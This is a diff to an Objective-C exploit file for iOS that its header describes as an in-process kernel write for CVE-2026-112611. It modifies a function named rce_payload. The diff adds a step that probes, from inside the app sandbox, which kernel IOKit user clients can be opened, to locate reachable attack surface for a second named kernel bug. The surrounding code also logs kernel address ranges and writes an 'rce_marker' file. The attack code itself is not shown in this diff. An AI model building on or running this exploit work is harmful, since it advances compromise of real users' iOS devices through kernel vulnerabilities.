@@ -1,4 +1,4 @@
-﻿// ---------------------------------------------------------------------------
+// ---------------------------------------------------------------------------
 // CVE-2026-112611 - in-process aimed WRITE, ported from the public recipe
 // (natsuk1 / Rust505 / SKVLENT "entry_v545_mmap_force.c" + marksvia's measured
 // store semantics).  No daemon, no entitlement, no device-side kludges:
@@ -20,6 +20,7 @@
 #import <Foundation/Foundation.h>
 #import <UIKit/UIKit.h>
 #import <CoreGraphics/CoreGraphics.h>
+#import <IOKit/IOKitLib.h>
 #import <dlfcn.h>
 #import <stdio.h>
 #import <string.h>
@@ -528,7 +529,47 @@ static void rce_payload(void) {
                   (unsigned long long)kmax, (unsigned long long)(kmin & ~0xfffffULL)]);
     }
 
-    // 4. marker file
+    // 5. kernel attack surface: which user clients can a sandboxed app actually
+    // open?  AVE (CVE-2026-84607) is the live kernel bug on this build, but its
+    // userclient refused to open earlier.  Measure every candidate in one run.
+    {
+        struct { const char *name; const char *cls; } cands[] = {
+            {"AppleAVEVideoEncoder", "AppleAVEVideoEncoder"},
+            {"AppleAVE2",            "AppleAVE2"},
+            {"AppleAVE",             "AppleAVE"},
+            {"IOSurfaceRoot",        "IOSurfaceRoot"},
+            {"IOSurface",            "IOSurface"},
+            {"IOGPUFamily",          "IOGPUFamily"},
+            {"IOGPU",                "IOGPU"},
+            {"AppleJPEGDriver",      "AppleJPEGDriver"},
+            {"AppleM2ScalerCSCDriver","AppleM2ScalerCSCDriver"},
+            {"AppleKeyStore",        "AppleKeyStore"},
+            {"IOTimeSync",           "IOTimeSync"},
+            {"IOHIDEventService",    "IOHIDEventService"},
+        };
+        int nc = (int)(sizeof cands / sizeof cands[0]);
+        int opened = 0;
+        for (int i = 0; i < nc; i++) {
+            io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                                IOServiceNameMatching(cands[i].cls));
+            if (!svc) {
+                AvePost([NSString stringWithFormat:@"112611 RCE: IOKit %-22s -> no service",
+                          cands[i].name]);
+                continue;
+            }
+            io_connect_t c = 0;
+            kern_return_t kr = IOServiceOpen(svc, mach_task_self(), 0, &c);
+            AvePost([NSString stringWithFormat:@"112611 RCE: IOKit %-22s -> IOServiceOpen kr=%d %@",
+                      cands[i].name, kr,
+                      kr == KERN_SUCCESS ? @"(OPEN)" : @"(refused)"]);
+            if (kr == KERN_SUCCESS) { opened++; IOServiceClose(c); }
+            IOObjectRelease(svc);
+        }
+        AvePost([NSString stringWithFormat:@"112611 RCE: kernel surface -> %d/%d user "
+                  "clients openable from the sandbox", opened, nc]);
+    }
+
+    // 6. marker file
     NSString *mp = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory,
                     NSUserDomainMask, YES).firstObject
                     stringByAppendingPathComponent:@"rce_marker.txt"];
